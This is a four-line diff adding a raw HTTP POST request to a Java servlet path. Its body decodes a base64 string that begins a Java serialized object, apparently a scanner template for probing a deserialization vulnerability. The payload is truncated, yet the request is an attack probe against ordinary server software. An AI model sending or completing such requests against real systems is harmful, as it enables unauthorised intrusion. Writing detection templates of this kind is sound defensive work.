@@ -1,0 +1,4 @@
+POST /servlet/~ufoe/jiuqisingleservlet HTTP/1.1
+Host:
+
+{{b64decode(rO0ABXNyABFqYXZhLnV0aWw)}}
